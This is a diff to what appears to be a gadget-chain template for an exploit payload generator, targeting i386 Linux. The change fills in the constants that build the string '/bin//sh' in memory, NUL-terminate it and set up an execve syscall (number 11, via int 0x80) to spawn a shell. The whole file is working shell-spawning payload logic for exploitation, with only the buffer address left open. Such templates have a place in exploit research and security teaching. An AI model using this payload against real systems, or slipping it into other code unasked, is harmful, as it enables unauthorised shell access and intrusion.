@@ -1,23 +1,25 @@
 ; execve("/bin//sh", NULL, NULL) via a direct syscall -> execve is syscall #11
 ; on i386. Linux x86 syscall convention: nr=eax, args=ebx, ecx, edx; int 0x80.
 
-; '//bin/sh' setup
-lc(REG1)
-lc(REG2)
-st(REG2, REG1)
-lc(REG1)
-lc(REG2)
-st(REG2, REG1)
+; '/bin//sh' setup, written as two 4-byte halves. The lc() constants (second
+; argument) are only used by --output-payload; &buf is target-dependent, so
+; those lc() are left blank (payload shows <SET VALUE>).
+lc(REG1, 0x6e69622f)   ; REG1 <- "/bin"  (little-endian)
+lc(REG2)               ; REG2 <- &buf
+st(REG2, REG1)         ; [buf]   <- "/bin"
+lc(REG1, 0x68732f2f)   ; REG1 <- "//sh"  (little-endian)
+lc(REG2)               ; REG2 <- &buf+4
+st(REG2, REG1)         ; [buf+4] <- "//sh"
 
-; NULL byte setup
-lc(REG1)
-lc(REG2)
-st(REG2, REG1)
+; NUL terminator
+lc(REG1, 0)            ; REG1 <- 0
+lc(REG2)               ; REG2 <- &buf+8
+st(REG2, REG1)         ; [buf+8] <- 0
 
 ; syscall arguments
-lc(ebx)          ; ebx <- &buf     path
-lc(ecx)          ; ecx <- 0        argv = NULL
-lc(edx)          ; edx <- 0        envp = NULL
-lc(eax)          ; eax <- 11       execve
+lc(ebx)                ; ebx <- &buf     path
+lc(ecx, 0)             ; ecx <- 0        argv = NULL
+lc(edx, 0)             ; edx <- 0        envp = NULL
+lc(eax, 11)            ; eax <- 11       execve
 
 ; raw([int], [0x80], [], [eax, ebx, ecx, edx]) ; Commented, as it is usually not a gadget
